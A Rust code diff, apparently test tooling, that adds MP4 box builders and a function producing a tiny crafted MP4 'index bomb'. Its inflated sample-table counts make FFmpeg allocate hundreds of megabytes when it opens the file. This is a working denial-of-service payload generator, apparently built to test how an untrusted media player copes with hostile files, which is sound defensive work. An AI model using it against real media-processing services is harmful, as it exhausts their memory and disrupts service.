@@ -363,3 +363,96 @@ impl Bits {
         }
     }
 }
+
+/// An MP4 box.
+fn mp4_box(kind: &[u8; 4], parts: &[&[u8]]) -> Vec<u8> {
+    let data = parts.concat();
+    [&(8 + data.len() as u32).to_be_bytes()[..], kind, &data].concat()
+}
+
+/// An MP4 "full" box: a box whose data starts with a version and flags.
+fn mp4_full(kind: &[u8; 4], version_flags: u32, parts: &[&[u8]]) -> Vec<u8> {
+    let head = version_flags.to_be_bytes();
+    mp4_box(kind, &[&[&head[..]], parts].concat())
+}
+
+fn be32(words: &[u32]) -> Vec<u8> {
+    words.iter().flat_map(|w| w.to_be_bytes()).collect()
+}
+
+/// An MP4 of about 600 bytes whose one video track says it has `samples`
+/// samples of one size, in one chunk. FFmpeg builds an index entry for each
+/// as it opens the file, before anything is decoded: 8 million samples took
+/// it 335 MB (FFmpeg 8.0.1), and the samples' data is not there.
+pub fn mp4_index_bomb(samples: u32) -> Vec<u8> {
+    let (w, h) = (64u32, 64u32);
+    let matrix = be32(&[0x10000, 0, 0, 0, 0x10000, 0, 0, 0, 0x4000_0000]);
+    let mvhd = mp4_full(
+        b"mvhd",
+        0,
+        &[
+            &be32(&[0, 0, 1000, samples, 0x10000]),
+            &[1, 0],
+            &[0; 10],
+            &matrix,
+            &[0; 24],
+            &be32(&[2]),
+        ],
+    );
+    let tkhd = mp4_full(
+        b"tkhd",
+        3,
+        &[
+            &be32(&[0, 0, 1, 0, samples, 0, 0]),
+            &[0; 8],
+            &matrix,
+            &be32(&[w << 16, h << 16]),
+        ],
+    );
+    let mdhd = mp4_full(
+        b"mdhd",
+        0,
+        &[&be32(&[0, 0, 25, samples]), &[0x55, 0xc4, 0, 0]],
+    );
+    let hdlr = mp4_full(b"hdlr", 0, &[&be32(&[0]), b"vide", &[0; 12], b"v\0"]);
+    let vmhd = mp4_full(b"vmhd", 1, &[&[0; 8]]);
+    let dinf = mp4_box(
+        b"dinf",
+        &[&mp4_full(
+            b"dref",
+            0,
+            &[&be32(&[1]), &mp4_full(b"url ", 1, &[])],
+        )],
+    );
+    // MPEG-4 Part 2, which an untrusted player decodes.
+    let entry = mp4_box(
+        b"mp4v",
+        &[
+            &[0; 6],
+            &[0, 1],
+            &[0; 16],
+            &[(w >> 8) as u8, w as u8, (h >> 8) as u8, h as u8],
+            &be32(&[0x48_0000, 0x48_0000, 0]),
+            &[0, 1],
+            &[0; 32],
+            &[0, 24, 0xff, 0xff],
+        ],
+    );
+    let stbl = mp4_box(
+        b"stbl",
+        &[
+            &mp4_full(b"stsd", 0, &[&be32(&[1]), &entry]),
+            &mp4_full(b"stts", 0, &[&be32(&[1, samples, 1])]),
+            &mp4_full(b"stsc", 0, &[&be32(&[1, 1, samples, 1])]),
+            // One size for every sample, so the count costs the file nothing.
+            &mp4_full(b"stsz", 0, &[&be32(&[1, samples])]),
+            &mp4_full(b"stco", 0, &[&be32(&[1, 0])]),
+        ],
+    );
+    let minf = mp4_box(b"minf", &[&vmhd, &dinf, &stbl]);
+    let mdia = mp4_box(b"mdia", &[&mdhd, &hdlr, &minf]);
+    let trak = mp4_box(b"trak", &[&tkhd, &mdia]);
+    let moov = mp4_box(b"moov", &[&mvhd, &trak]);
+    let ftyp = mp4_box(b"ftyp", &[b"isom", &be32(&[0x200]), b"isomiso2mp41"]);
+    [ftyp, moov, mp4_box(b"mdat", &[&[0; 16]])].concat()
+}
